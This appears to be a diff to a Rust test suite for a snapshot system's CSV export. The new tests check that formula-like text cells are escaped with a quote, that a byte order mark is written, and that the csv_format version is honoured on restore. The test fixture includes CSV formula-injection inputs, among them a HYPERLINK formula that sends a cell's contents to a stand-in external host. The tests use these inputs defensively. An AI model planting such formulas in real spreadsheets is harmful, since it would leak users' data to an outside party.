@@ -205,6 +205,7 @@ fn test_spec_5_2_manifest_shape() {
         "hi_lam",
         "hi_seq",
         "engine",
+        "csv_format",
         "tables",
     ]
     .into_iter()
@@ -221,6 +222,7 @@ fn test_spec_5_2_manifest_shape() {
         "\"hi_lam\"",
         "\"hi_seq\"",
         "\"engine\"",
+        "\"csv_format\"",
         "\"tables\"",
     ] {
         let found = text[cursor..]
@@ -234,6 +236,7 @@ fn test_spec_5_2_manifest_shape() {
     assert_eq!(json["app"], APP);
     assert_eq!(json["created"], "2026-08-30T03:00:00.000Z");
     assert_eq!(json["hi_lam"], 3);
+    assert_eq!(json["csv_format"], 2);
     assert_eq!(
         json["hi_seq"],
         serde_json::json!({ fixture.dev.clone(): 3 })
@@ -980,6 +983,195 @@ fn test_spec_2_1_typed_columns_survive_csv() {
         digests,
         "tier 2 and the replay disagree"
     );
+}
+
+/// Text cells a spreadsheet would run as a formula, a value that genuinely starts with a
+/// single quote, non-ASCII text, and negative numbers, as `(id, name)` pairs. The `minus`
+/// row also holds a negative `DECIMAL` and `BIGINT`.
+const FORMULA_CELLS: &[(&str, &str)] = &[
+    ("eq", "=1+2"),
+    (
+        "link",
+        r#"=HYPERLINK("https://example.invalid/?d="&A2,"Open")"#,
+    ),
+    ("plus", "+1"),
+    ("minus", "-x"),
+    ("at", "@SUM(A1)"),
+    ("tab", "\tx"),
+    ("cr", "\rx"),
+    ("quote", "'tis"),
+    ("quoted_eq", "'=already"),
+    ("lone_quote", "'"),
+    ("accent", "José"),
+    ("plain", "plain words"),
+];
+
+fn seed_formula_cells(fixture: &Fixture) {
+    let dev = fixture.dev.clone();
+    let ts = ts_offset_secs(-60);
+    for (index, (id, name)) in FORMULA_CELLS.iter().enumerate() {
+        let mut d = serde_json::json!({ "name": name });
+        if *id == "minus" {
+            d["copay_amount"] = "-12.34".into();
+            d["count"] = "-5".into();
+        }
+        let n = u64::try_from(index).unwrap() + 1;
+        fixture.append(&event(n, n, &ts, &dev, "thing", id, Some(&d.to_string())));
+    }
+}
+
+/// `spec/protocol.md §5.1` — each CSV starts with a byte order mark, a text cell that
+/// starts with a formula character or a single quote is written behind one more quote,
+/// and a number is written as its digits whatever its sign.
+#[test]
+fn test_spec_5_1_csv_guards_formula_cells_and_starts_with_a_byte_order_mark() {
+    let fixture = Fixture::open(TYPED_DDL);
+    seed_formula_cells(&fixture);
+    let snapshot = fixture.snapshot(jiff::Timestamp::now());
+
+    let csv = fs::read_to_string(snapshot.dir.join("thing.csv")).unwrap();
+    assert!(
+        csv.starts_with("\u{feff}id,name,copay_amount,count,ok,filled_on,seen_at,tags\n"),
+        "{csv:?}"
+    );
+    for line in [
+        "\neq,'=1+2,",
+        "\nlink,\"'=HYPERLINK(\"\"https://example.invalid/?d=\"\"&A2,\"\"Open\"\")\",",
+        "\nplus,'+1,",
+        "\nminus,'-x,-12.34,-5,",
+        "\nat,'@SUM(A1),",
+        "\ntab,'\tx,",
+        "\ncr,\"'\rx\",",
+        "\nquote,''tis,",
+        "\nquoted_eq,''=already,",
+        "\nlone_quote,'',",
+        "\naccent,José,",
+        "\nplain,plain words,",
+    ] {
+        assert!(csv.contains(line), "{line:?} not in {csv:?}");
+    }
+
+    let manifest: serde_json::Value = serde_json::from_str(
+        &fs::read_to_string(snapshot.dir.join(snapshot::MANIFEST_FILE)).unwrap(),
+    )
+    .unwrap();
+    assert_eq!(manifest["csv_format"], 2);
+}
+
+/// `spec/protocol.md §5.3` tier 2 — the reader removes the byte order mark and exactly the
+/// one quote the writer added, so every value comes back as it was in the log.
+#[test]
+fn test_spec_5_3_tier2_removes_the_formula_guard_and_the_byte_order_mark() {
+    let fixture = Fixture::open(TYPED_DDL);
+    seed_formula_cells(&fixture);
+    let snapshot = fixture.snapshot(jiff::Timestamp::now());
+    flip_byte(&snapshot.dir.join("thing.sqlite"));
+
+    let (mut fixture, restored) = fixture.reopen_restoring(TYPED_DDL);
+    assert_eq!(restored.tier, Tier::Csv, "{restored:?}");
+    for (id, name) in FORMULA_CELLS {
+        assert_eq!(fixture.cell("thing", id, "name"), *name, "row {id}");
+    }
+    assert_eq!(fixture.cell("thing", "minus", "copay_amount"), "-12.34");
+    assert_eq!(fixture.cell("thing", "minus", "count"), "-5");
+
+    let digests = fixture.digests("thing");
+    fixture.rematerialize();
+    assert_eq!(
+        fixture.digests("thing"),
+        digests,
+        "tier 2 and the replay disagree"
+    );
+}
+
+/// Rewrites a snapshot's `thing.csv` and its manifest by hand, keeping the checksum right,
+/// and breaks the SQLite file so the restore has to read the CSV.
+fn rewrite_csv_tier(dir: &std::path::Path, csv: &str, csv_format: Option<u32>) {
+    fs::write(dir.join("thing.csv"), csv).unwrap();
+    let path = dir.join(snapshot::MANIFEST_FILE);
+    let mut manifest: serde_json::Value =
+        serde_json::from_str(&fs::read_to_string(&path).unwrap()).unwrap();
+    let object = manifest.as_object_mut().unwrap();
+    match csv_format {
+        Some(number) => object.insert("csv_format".to_owned(), number.into()),
+        None => object.remove("csv_format"),
+    };
+    manifest["tables"][0]["csv_sha256"] = common::sha256_hex(csv).into();
+    fs::write(&path, serde_json::to_string_pretty(&manifest).unwrap()).unwrap();
+    flip_byte(&dir.join("thing.sqlite"));
+}
+
+/// `spec/protocol.md §5.3` — a snapshot written before `csv_format` existed has no byte
+/// order mark and no guard, and tier 2 reads every cell of it exactly as stored.
+#[test]
+fn test_spec_5_3_tier2_reads_a_snapshot_without_csv_format_unchanged() {
+    let fixture = Fixture::open(TYPED_DDL);
+    let dev = fixture.dev.clone();
+    let ts = ts_offset_secs(-60);
+    fixture.append(&event(
+        1,
+        1,
+        &ts,
+        &dev,
+        "thing",
+        "old",
+        Some(r#"{"name":"'=kept","count":"-5"}"#),
+    ));
+    let snapshot = fixture.snapshot(jiff::Timestamp::now());
+    rewrite_csv_tier(
+        &snapshot.dir,
+        "id,name,copay_amount,count,ok,filled_on,seen_at,tags\nold,'=kept,,-5,,,,\n",
+        None,
+    );
+
+    let (mut fixture, restored) = fixture.reopen_restoring(TYPED_DDL);
+    assert_eq!(restored.tier, Tier::Csv, "{restored:?}");
+    assert_eq!(fixture.cell("thing", "old", "name"), "'=kept");
+    assert_eq!(fixture.cell("thing", "old", "count"), "-5");
+
+    let digests = fixture.digests("thing");
+    fixture.rematerialize();
+    assert_eq!(
+        fixture.digests("thing"),
+        digests,
+        "tier 2 and the replay disagree"
+    );
+}
+
+/// `spec/protocol.md §5.3` — a `csv_format` this build does not know is not guessed at:
+/// tier 2 is skipped as unreadable and the replay builds the tables.
+#[test]
+fn test_spec_5_3_an_unknown_csv_format_is_not_read() {
+    let fixture = Fixture::open(TYPED_DDL);
+    let dev = fixture.dev.clone();
+    let ts = ts_offset_secs(-60);
+    fixture.append(&event(
+        1,
+        1,
+        &ts,
+        &dev,
+        "thing",
+        "a",
+        Some(r#"{"name":"=1+2"}"#),
+    ));
+    let snapshot = fixture.snapshot(jiff::Timestamp::now());
+    rewrite_csv_tier(
+        &snapshot.dir,
+        "id,name,copay_amount,count,ok,filled_on,seen_at,tags\na,'=1+2,,,,,,\n",
+        Some(99),
+    );
+
+    let (fixture, restored) = fixture.reopen_restoring(TYPED_DDL);
+    assert_eq!(restored.tier, Tier::Replay, "{restored:?}");
+    assert_eq!(restored.skipped[1].tier, Tier::Csv, "{restored:?}");
+    assert!(
+        matches!(
+            &restored.skipped[1].reason,
+            SkipReason::ManifestUnreadable { problem } if problem.contains("csv_format 99")
+        ),
+        "{restored:?}"
+    );
+    assert_eq!(fixture.cell("thing", "a", "name"), "=1+2");
 }
 
 // ---------------------------------------------------------------------------------------
